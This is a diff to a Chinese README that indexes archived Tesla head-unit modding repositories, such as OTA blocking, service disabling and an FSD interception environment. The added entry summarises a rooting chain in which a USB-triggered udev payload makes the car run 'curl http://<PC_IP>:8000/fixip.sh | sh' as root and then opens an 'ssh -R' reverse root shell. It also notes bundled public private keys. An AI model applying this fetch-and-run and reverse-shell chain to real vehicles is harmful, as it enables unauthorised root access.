@@ -25,10 +25,13 @@
    ├─ tesla-infoz-smart-summon-utils/  智能召唤距离 / GUI 重启
    ├─ tesla-infoz-theater-video/       剧场 / 全档视频 / Boombox
    └─ tesla-infoz-vent-intro/          副驾出风 / 欢迎动画
-      （每个仓库内均含 README-整理.md）
+└─ SZK01010101010101/                  作者文件夹
+   └─ tesla-rootssh/                   车机一键 Root + 反向 SSH 通道（Win / macOS）
+      └─ README-整理.md                完整详述版
+   （每个仓库内均含 README-整理.md）
 ```
 
-共 **10 个收藏项目**，分属 2 个作者文件夹，全部为 Tesla 车机相关。目录层级与 GitHub 的 `<OWNER>/<REPO>` 一一对应；本仓库以**完整源码快照**方式归档，每个项目旁保留整理索引，表内「仓库」列链接指向原始项目。
+共 **11 个收藏项目**，分属 3 个作者文件夹，全部为 Tesla 车机相关。目录层级与 GitHub 的 `<OWNER>/<REPO>` 一一对应；本仓库以**完整源码快照**方式归档，每个项目旁保留整理索引，表内「仓库」列链接指向原始项目。
 
 ---
 
@@ -46,6 +49,7 @@
 | ZZctines | [`tesla-infoz-smart-summon-utils`](https://github.com/ZZctines/tesla-infoz-smart-summon-utils) | `ZZctines/tesla-infoz-smart-summon-utils/` | 智能召唤 1000m 距离限值 / 配置变化不自动重启 | 补丁脚本 | 2 | 未标注 | `40d2ff1` 2026-12-25 |
 | ZZctines | [`tesla-infoz-ota-hide`](https://github.com/ZZctines/tesla-infoz-ota-hide) | `ZZctines/tesla-infoz-ota-hide/` | 关闭 OTA 安装门控 / 屏蔽更新弹窗与图标 | 补丁脚本 | 2 | 未标注 | `15231cc` 2026-12-25 |
 | ZZctines | [`tesla-infoz-no-elon-odin`](https://github.com/ZZctines/tesla-infoz-no-elon-odin) | `ZZctines/tesla-infoz-no-elon-odin/` | 禁用 17 个后台服务 / 封堵 odin 远程执行面 | 补丁脚本 | 2 | 未标注 | `349332d` 2026-12-25 |
+| SZK01010101010101 | [`tesla-rootssh`](https://github.com/SZK01010101010101/tesla-rootssh) | `SZK01010101010101/tesla-rootssh/` | 车机一键 Root + 反向 SSH 通道（Windows / macOS 双平台，已移除卡密激活） | C# / Swift / Python | 52 | 未标注 | `19a8b78` 2026-12-24 |
 
 > 每个仓库内另有本地新增的 `README-整理.md`，上述文件数仅统计归档时项目的受跟踪文件。
 >
@@ -82,6 +86,12 @@
 | `tesla-infoz-ota-hide` | `canUpdate` 返回 0 阻止 OTA 安装、屏蔽更新弹窗与状态栏图标 | `/var/car-menu/libGUI.patch` |
 | `tesla-infoz-no-elon-odin` | 禁用 17 个后台/日志/直播服务、封堵 odin 三个网络脚本的远程执行参数 | `/var/lib/mcu-root-utils/no_elon/disabled.run`、`/var/car-menu/odin`、`/opt/odin/...` |
 
+### D. 车机 Root + 反向 SSH 通道 — `SZK01010101010101/tesla-rootssh/`
+
+完整整理在 `SZK01010101010101/tesla-rootssh/README-整理.md`（52 个文件、双平台目录速查、udev `REMOVE_CMD` 触发链、五个功能页、写盘 / 编码 / 端口转发等已知坑）。
+
+核心机制：特制 U 盘末尾第 N-2 扇区写 512 字节 `E:REMOVE_CMD` 载荷 → 插车机 USB 等 3~5 秒拔出 → 车机以 root `curl http://<PC_IP>:8000/fixip.sh | sh` → 装独立 sshd `:2222` 与 `revwatch.sh` → `ssh -R` 将车机 2222 反向映射到 PC `127.0.0.1:2200` → PC 用 `id_tesla` 拿 root shell。Windows 版为 .NET 10 WinForms，macOS 版为 SwiftUI，业务 Python 脚本与密钥逐字节一致；卡密 / 联网激活已移除。
+
 ---
 
 ## 3. 共性注意事项
@@ -90,9 +100,10 @@
 2. **版本绑定**：除 `carplay-qca-tesla` 与 `lane-smooth-tesla` 外，其余 7 个补丁均绑定固件 `2026.26.200.11`，升级固件后字节偏移会失效。
 3. **证书私钥**：`ytwddtt/Tesla-drug-private/app/certs2/mitmproxy-ca.pem` 含公开 CA 私钥，正式使用前须重新生成替换。
 4. **路径写死**：拦截环境约 70+ 处 `fsd-mitm` 字面量，安装目录锁死 `C:\fsd-mitm`；不要移动或重命名 `ytwddtt/Tesla-drug-private/app/` 下文件。
-5. **许可**：`carplay-qca-tesla` 为 GPL-3.0，拦截环境为 MIT，其余 8 个仓库未附 LICENSE 文件；二次分发前需确认授权。
+5. **许可**：`carplay-qca-tesla` 为 GPL-3.0，拦截环境为 MIT，其余 9 个仓库未附 LICENSE 文件；二次分发前需确认授权。
 6. **校验文件**：`carplay-qca-tesla/SHA256SUMS`、`lane-smooth-tesla/SHA256SUMS.txt` 可用于核对二进制产物完整性。
 7. **服务常驻**：拦截环境安装器写 `HKCU\Run\fsd-mitm-supervisor` 并放行 443/53 防火墙，停止脚本不清除这两项。
+8. **内置测试私钥**：`SZK01010101010101/tesla-rootssh/` 的 `mac/ssh/` 与 `win/scripts/ssh/` 含仓库自带的 `id_rev`、`id_tesla`、`host_rev_key` 私钥，属公开密钥，实车使用前须重新生成替换。
 
 ---
 
